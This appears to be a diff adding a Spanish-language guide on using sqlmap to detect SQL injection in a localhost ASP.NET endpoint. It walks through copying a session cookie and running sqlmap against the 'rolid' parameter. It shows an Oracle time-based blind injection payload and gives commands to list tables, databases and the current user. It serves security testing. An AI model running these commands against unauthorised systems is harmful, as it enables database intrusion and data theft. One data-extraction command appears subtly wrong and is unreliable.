@@ -1,0 +1,87 @@
+# ========================================
+# GUÍA: DETECCIÓN DE INYECCIÓN SQL CON SQLMAP
+# ========================================
+
+# ¿QUÉ ES SQLMAP?
+# ========================================
+# SQLMap es una herramienta de código abierto que automatiza la detección y explotación
+# de vulnerabilidades de inyección SQL en aplicaciones web. Permite identificar si una
+# aplicación es susceptible a ataques de inyección SQL y extraer información de la base de datos.
+
+# PASO 1: INSTALACIÓN DE SQLMAP
+# ========================================
+# Requisito: Python 3 debe estar instalado en tu sistema
+#
+# Instala sqlmap ejecutando:
+pip3 install sqlmap
+
+# PASO 2: OBTENER LA COOKIE DE SESIÓN
+# ========================================
+# Para realizar pruebas autenticadas, necesitas obtener la cookie de sesión:
+#
+# 1. Abre tu navegador web
+# 2. Inicia sesión en la aplicación web que deseas probar
+# 3. Abre las Herramientas de Desarrollador (F12)
+# 4. Ve a la pestaña "Application" o "Storage"
+# 5. En la sección de "Cookies", busca "ASP.NET_SessionId"
+# 6. Copia el valor completo (ejemplo: ASP.NET_SessionId=zfv4ofj2kxvfs00huluwdi4r)
+#
+# Esta cookie permitirá que sqlmap mantenga una sesión autenticada durante el escaneo.
+
+# PASO 3: EJECUTAR SQLMAP PARA DETECTAR INYECCIÓN SQL
+# ========================================
+# Ejecuta el siguiente comando desde la consola, reemplazando los valores según tu caso:
+#
+# Parámetros explicados:
+#   -u: URL del endpoint vulnerable
+#   --data: Parámetros POST a enviar (clave=valor)
+#   -p: Parámetro específico a probar para inyección SQL
+#   --cookie: Cookie de sesión para mantener autenticación
+#
+# Comando:
+sqlmap -u http://localhost:5000/AccessMainteiner/getAccesos/ --data="rolid=ADMIN" -p rolid --cookie="ASP.NET_SessionId=zfv4ofj2kxvfs00huluwdi4r"
+
+# PASO 4: ESPERAR RESULTADOS Y ANALIZAR
+# ========================================
+# SQLMap ejecutará varias pruebas de inyección SQL. Esto puede tomar algunos minutos.
+# Los resultados mostrarán si la aplicación es vulnerable y qué tipo de inyección SQL se detectó.
+
+# PASO 5: INTERPRETAR LOS RESULTADOS
+# ========================================
+# Ejemplo de salida exitosa (vulnerabilidad detectada):
+#
+# Parameter: rolid (POST)
+#     Type: time-based blind
+#     Title: Oracle AND time-based blind
+#     Payload: rolid=ADMIN' AND 8341=DBMS_PIPE.RECEIVE_MESSAGE(CHR(101)||CHR(112)||CHR(81)||CHR(87),5) AND 'SaAo'='SaAo
+# 
+# [13:53:58] [INFO] the back-end DBMS is Oracle
+# web server operating system: Windows 10 or 11 or 2016 or 2019 or 2022
+# web application technology: Microsoft IIS 10.0, ASP.NET 4.0.30319, ASP.NET
+# back-end DBMS: Oracle
+#
+# Explicación de los resultados:
+#   - Parameter: El parámetro vulnerable ("rolid" en este caso)
+#   - Type: Tipo de inyección detectada (time-based blind es cuando no hay respuesta visible)
+#   - Payload: El código SQL inyectado que confirma la vulnerabilidad
+#   - DBMS: Sistema de gestión de base de datos identificado (Oracle)
+#   - SO: Sistema operativo del servidor web
+#   - Tecnología web: Tecnología usada en la aplicación
+
+# PASO 6: EXTRAER ESQUEMA DE LA BASE DE DATOS
+# ========================================
+# Una vez confirmada la vulnerabilidad, puedes extraer información de la BD:
+#
+# Para listar todas las tablas en la base de datos:
+sqlmap -u http://localhost:5000/AccessMainteiner/getAccesos/ --data="rolid=ADMIN" -p rolid --cookie="ASP.NET_SessionId=zfv4ofj2kxvfs00huluwdi4r" --tables
+
+# COMANDOS ADICIONALES ÚTILES:
+# ========================================
+# Para extraer datos de una tabla específica:
+# sqlmap -u [URL] --data="[PARÁMETROS]" -p [PARÁMETRO] --cookie="[COOKIE]" --table -D [BASE_DATOS] -T [TABLA]
+#
+# Para obtener todas las bases de datos:
+# sqlmap -u [URL] --data="[PARÁMETROS]" -p [PARÁMETRO] --cookie="[COOKIE]" --dbs
+#
+# Para obtener información del usuario y permisos de la base de datos:
+# sqlmap -u [URL] --data="[PARÁMETROS]" -p [PARÁMETRO] --cookie="[COOKIE]" --current-user
